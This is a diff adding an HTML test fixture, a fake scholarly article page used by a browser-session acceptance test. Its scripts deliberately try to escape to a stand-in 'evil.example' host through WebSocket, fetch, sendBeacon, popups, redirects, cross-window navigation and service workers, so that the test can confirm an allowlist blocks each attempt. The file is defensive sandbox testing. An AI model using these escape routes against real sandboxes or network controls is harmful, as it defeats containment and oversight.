@@ -1,0 +1,125 @@
+<!DOCTYPE html>
+<html><head>
+<title>Fixture Article</title>
+<meta name="citation_pdf_url" content="http://cdn.publisher.example/paper.pdf">
+<meta name="citation_title" content="Fixture Article">
+<meta name="citation_author" content="Author, A">
+</head><body>
+<article class="article-body">
+<h1>Fixture Article</h1>
+<section class="fulltext">
+<p>A fixture page the browser-session acceptance test navigates to. Every
+escape route the #255 spike measured is attempted from here; the allowlist
+must block every one, so the "evil" server never records a hit.</p>
+<p>The body is padded out to a plausible full-text length so the HTML
+fulltext fallback's structural + length heuristic can fire when the PDF
+path is not taken. Lorem ipsum dolor sit amet, consectetur adipiscing elit.
+Pellentesque condimentum, mauris in posuere scelerisque, enim justo
+interdum lorem, at mattis urna metus a tortor. Vestibulum ac dolor at
+velit cursus imperdiet. Integer dignissim, sem at pretium rutrum, nisi
+leo convallis velit, quis luctus arcu metus a leo. Donec non nisl nec
+nulla porta malesuada. Fusce ac turpis quis velit sagittis tincidunt
+nec vitae tortor. Praesent et magna in nulla sodales porttitor. Nullam
+euismod, eros in cursus vulputate, mauris lectus faucibus magna, quis
+pulvinar leo nulla et sapien. Curabitur a magna at lacus consequat
+cursus. Suspendisse potenti.</p>
+<p>Sed ac magna a sapien convallis fringilla. Donec at arcu vitae nisi
+pulvinar vehicula. In hac habitasse platea dictumst. Vivamus sit amet
+sapien a enim scelerisque fermentum. Nullam laoreet magna nec leo
+fermentum, in dictum nisi porttitor. Phasellus tristique tempus eros,
+sed convallis arcu posuere et.</p>
+</section>
+
+<table id="t1">
+  <caption>Table 1. Results</caption>
+  <tr><th>a</th><th>b</th></tr>
+  <tr><td>1</td><td>2</td></tr>
+  <tr><td rowspan="2">L</td><td>x</td></tr>
+  <tr><td>y</td></tr>
+</table>
+
+<figure>
+  <img src="/fig1.png" alt="A figure">
+  <figcaption>Figure 1. Caption for figure 1.</figcaption>
+</figure>
+
+<a href="/suppl.pdf">Supplementary Information</a>
+
+<iframe id="evil-iframe" src="http://evil.example/iframe-src"></iframe>
+
+<script>
+// WebSocket to a hostname that is NOT in host_map. `Fetch.enable` does
+// not intercept WebSocket in Chrome's CDP (documented in
+// browser_session/cdp.rs), so the only guard against this is the
+// layer-1 `--host-resolver-rules` wall. Under the protected
+// configuration `ws-evil.example` is caught by `MAP * ~NOTFOUND` and
+// never resolves; Chrome never opens a socket, so the evil server
+// never sees the WS upgrade. Under the control configuration the test
+// adds `ws-evil.example` to `host_map`, the resolver lets it through,
+// and the evil server records the WS Upgrade — proof the protection
+// was doing real work.
+try { new WebSocket("ws://ws-evil.example/ws"); } catch (e) {}
+</script>
+
+<script>
+// Every escape route that the #255 spike measured. Each uses the evil
+// origin at http://evil.example; --host-resolver-rules maps that
+// hostname to 127.0.0.2:<port> and the fetch-level allowlist refuses it,
+// so neither layer can let the escape through.
+const E = "http://evil.example";
+try { window.open(E + "/popup"); } catch (e) {}
+try { fetch(E + "/fetch", {mode: "no-cors"}).catch(()=>{}); } catch (e) {}
+try { navigator.sendBeacon(E + "/beacon", "x"); } catch (e) {}
+try {
+  const a = document.createElement("a");
+  a.href = E + "/blank"; a.target = "_blank";
+  document.body.append(a); a.click();
+} catch (e) {}
+// A real HTTP redirect from the publisher's own origin to a non-publisher
+// origin. The browser follows the 302, hits `http://evil.example/redirected`,
+// and the per-request allowlist refuses. "A redirect to a non-publisher
+// origin is blocked" is this test's acceptance criterion 1.
+try { fetch("/redirect", {redirect: "follow", mode: "no-cors"}).catch(()=>{}); } catch (e) {}
+// JS-driven navigation of a sibling window: setTimeout inside a popup
+// could escape here. We use an anchor click because a popup blocker is
+// disabled in the test. The attempted JS nav is the window.open above,
+// followed by this location-assign via an about:blank popup.
+try {
+  const w2 = window.open("about:blank", "evilw");
+  if (w2) {
+    try { w2.location = E + "/js-nav"; } catch (e) {}
+  }
+} catch (e) {}
+// Dedicated worker served from the publisher's own origin at /worker.js.
+// The parent's Fetch interception (R2 (c) layer 2) catches the worker's
+// top-level fetch; the resolver rules (layer 1) cover the hostname.
+try { new Worker("/worker.js"); } catch (e) {}
+// Service worker served from the publisher origin at /sw.js. On a secure
+// origin (the test launches Chrome with
+// --unsafely-treat-insecure-origin-as-secure=http://publisher.example)
+// Chrome accepts the register; the SW's own fetch (both install-time
+// and top-level) must land on the layer-2 Fetch handler and be denied.
+//
+// When the SW activates and calls `clients.claim()`, the page gains a
+// non-null `navigator.serviceWorker.controller`. We listen for the
+// `controllerchange` event and only then do a same-origin fetch to
+// `/sw-controlled`. The publisher fixture counts that path; the
+// acceptance test asserts the counter is positive BEFORE asserting the
+// SW-originated escapes were denied, so the SW-escape observation is
+// not vacuous.
+try {
+  navigator.serviceWorker && navigator.serviceWorker.register("/sw.js").then(reg => {
+    if (navigator.serviceWorker.controller) {
+      try { fetch("/sw-controlled"); } catch (_) {}
+    }
+    navigator.serviceWorker.addEventListener("controllerchange", () => {
+      if (navigator.serviceWorker.controller) {
+        try { fetch("/sw-controlled"); } catch (_) {}
+      }
+    });
+  }).catch(e => {
+    window.__sw_error = String(e);
+  });
+} catch (e) { window.__sw_error = String(e); }
+</script>
+</body></html>
